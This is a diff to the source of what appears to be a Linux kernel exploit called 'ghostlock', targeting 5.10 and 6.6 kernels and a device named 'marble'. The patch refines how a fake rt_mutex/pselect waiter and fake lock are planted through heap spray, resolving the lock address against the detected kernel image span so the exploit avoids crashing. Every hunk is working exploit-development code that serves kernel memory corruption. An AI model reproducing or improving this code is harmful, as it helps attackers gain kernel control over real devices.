@@ -187,7 +187,11 @@ namespace ghostlock::route {
             return ov[0] != '0' && ov[0] != 'f' && ov[0] != 'F' &&
                    ov[0] != 'n' && ov[0] != 'N';
         }
-        return ghostlock::profile::empty_zero_page() != 0;
+        /* A profile without the field resolves to the image base itself
+         * (offset 0 = _text, code, not the zero page): treat it as absent and
+         * keep the legacy spray target instead of planting a lock there. */
+        return ghostlock::profile::empty_zero_page() >
+               ghostlock::kernel::KIMAGE_TEXT_BASE;
     }
 
     bool lockzero_exhausted() noexcept {
@@ -364,6 +368,30 @@ namespace ghostlock::route {
             const uintptr_t task_field = split_waiter
                                              ? session::g_exploit_session.heap.current.fake_task
                                              : ghostlock::profile::slide_init_task();
+            /* pass4, crash #10 (marble / 5.10.236): the lockzero target must
+             * not be the raw image VA from empty_zero_page() — that is
+             * KIMAGE_TEXT_BASE + offset = 0xffffffc08298e000, unmapped
+             * (pgd=0), because profile offsets anchor at _text
+             * 0xffffffc008000000. Resolve through data_alias(), the same
+             * runtime base/slide path as the W1 target, and fail closed when
+             * the candidate lands outside the detected image span: fall back
+             * to the legacy spray page (mode=guard) rather than plant a lock
+             * the PI walk cannot map. A wrong-but-mapped fallback beats a
+             * right-but-unmapped panic. */
+            const auto img_span = profile::detected_image_span();
+            bool lockzero_ok = lockzero_target_enabled();
+            uintptr_t zbase = 0;
+            if (lockzero_ok) {
+                zbase = profile::empty_zero_page_alias();
+                if (!img_span.contains(zbase) || zbase > img_span.hi - 0x1000) {
+                    pr_warning("pselect lock_target mode=guard zero=%016zx "
+                               "span=[%016zx,%016zx) outside detected image; "
+                               "using spray page\n",
+                               (size_t) zbase, (size_t) img_span.lo,
+                               (size_t) img_span.hi);
+                    lockzero_ok = false;
+                }
+            }
             struct pselect_waiter_word words[] = {
                 /* UPSTREAM layout, execution-verified against the exact
                  * v5.10.136 lib/rbtree.c in /tmp/rbtest: pc=VALUE, right=0,
@@ -403,16 +431,12 @@ namespace ghostlock::route {
                  * traverse a dead node (VM: spin; device: watchdog reboot
                  * during W2). Fresh slot per route: 0x1000/0x40 = 64 slots,
                  * enough for W1+W2+W3 attempts of one run. */
-                {9, (lockzero_target_enabled()
-                         ? []() -> uintptr_t {
+                {9, (lockzero_ok
+                         ? [&]() -> uintptr_t {
                                static uint32_t slot = 0;
                                g_lockzero_slots.fetch_add(1, std::memory_order_relaxed);
-                               const uintptr_t off = 0x40 * (slot++ & 0x3f);
-                               const uintptr_t zbase = getenv("GL_KERNEL_VBASE")
-                                   ? strtoull(getenv("GL_KERNEL_VBASE"), nullptr, 16) +
-                                         (ghostlock::profile::empty_zero_page() -
-                                          ghostlock::kernel::KIMAGE_TEXT_BASE)
-                                   : ghostlock::profile::empty_zero_page();
+                               const uintptr_t off =
+                                       static_cast<uintptr_t>(0x40) * (slot++ & 0x3f);
                                return zbase + off;
                            }()
                          : (session::g_exploit_session.heap.current.fake_lock)), "lock"},
@@ -430,16 +454,22 @@ namespace ghostlock::route {
              * fix from logs alone. lock_mode=zero means the fake lock is
              * empty_zero_page (all-zero; the walk reads rb_leftmost=0 -> NULL,
              * no BUG_ON deref); lock_mode=spray is the legacy reclaimed page
-             * (the crash vector when its base holds mm-template residue). */
+             * (the crash vector when its base holds mm-template residue).
+             * pass4, crash #10: lock_mode=guard means lockzero was requested
+             * but the resolved VA failed the detected-image-span check (the
+             * safety net, reported not fatal) and the spray page was planted;
+             * img_base/img_end are the detected image span the check used. */
             pr_info("pselect lock_target mode=%s lock=%016zx fake_lock=%016zx "
                     "tree_pc=%016zx tree_left=%016zx task=%016zx "
-                    "lockzero_used=%d\n",
-                    lockzero_target_enabled() ? "zero" : "spray",
+                    "lockzero_used=%d img_base=%016zx img_end=%016zx\n",
+                    lockzero_ok ? "zero"
+                                : (lockzero_target_enabled() ? "guard" : "spray"),
                     (size_t) words[7].value,
                     (size_t) session::g_exploit_session.heap.current.fake_lock,
                     (size_t) words[0].value, (size_t) words[2].value,
                     (size_t) words[6].value,
-                    g_lockzero_slots.load(std::memory_order_relaxed));
+                    g_lockzero_slots.load(std::memory_order_relaxed),
+                    (size_t) img_span.lo, (size_t) img_span.hi);
         } else {
             /* 6.6 rt_mutex_waiter with rb_node tree/pi_tree */
             struct pselect_waiter_word words[] = {
